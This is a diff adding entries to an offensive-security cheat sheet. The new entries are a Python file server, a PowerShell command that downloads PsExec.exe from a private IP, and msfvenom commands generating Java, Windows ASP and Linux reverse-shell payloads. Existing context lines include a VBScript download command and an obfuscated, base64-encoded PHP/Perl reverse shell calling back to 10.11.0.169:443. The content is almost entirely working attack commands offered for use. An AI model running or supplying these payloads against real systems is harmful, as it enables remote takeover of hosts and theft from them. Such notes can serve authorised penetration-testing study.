@@ -81,6 +81,9 @@
 #### * File Transfers
 
 ***
+##### Running a Python Web HTTP Server
+
+`python -m SimpleHTTPServer 80`
 
 ##### In Windows Environment
 
@@ -137,6 +140,10 @@
 
 ###### Execute
 `cscript wget.vbs http://10.1.1.1/file.exe file.exe`
+
+
+###### Powershell Download
+`powershell -c "(new-object System.Net.WebClient).DownloadFile('http://10.11.0.169/PsExec.exe','C:\Users\Bethany\Desktop\PsExec.exe')"`
 
 ##### In Linux Environment
 
@@ -200,3 +207,18 @@ nano/vi the file and copy paste in.
 
 `<?php $i=base64_decode("cGVybCAtZSAndXNlIFNvY2tldDskaT0iMTAuMTEuMC4xNjkiOyRwPTQ0Mztzb2NrZXQoUyxQRl9JTkVULFNPQ0tfU1RSRUFNLGdldHByb3RvYnluYW1lKCJ0Y3AiKSk7aWYoY29ubmVjdChTLHNvY2thZGRyX2luKCRwLGluZXRfYXRvbigkaSkpKSl7b3BlbihTVERJTiwiPiZTIik7b3BlbihTVERPVVQsIj4mUyIpO29wZW4oU1RERVJSLCI+JlMiKTtleGVjKCIvYmluL3NoIC1pIik7fTsn==");echo system($i);?>`
 
+#### * MSFVenom
+***
+
+
+##### Java
+
+`msfvenom -p java/shell_reverse_tcp LHOST=10.1.1.1 LPORT=4444 -f war > test.war`
+
+##### Windows
+
+`msfvenom -p windows/shell_reverse_tcp LHOST=10.10.10.10 LPORT=4443 -f asp -e x86/shikata_ga_nai -o shell.asp`
+
+##### Linux x86
+
+`msfvenom -p linux/x86/shell_reverse_tcp LHOST=10.11.0.105 LPORT=443 EXITFUNC=process -f js_le`
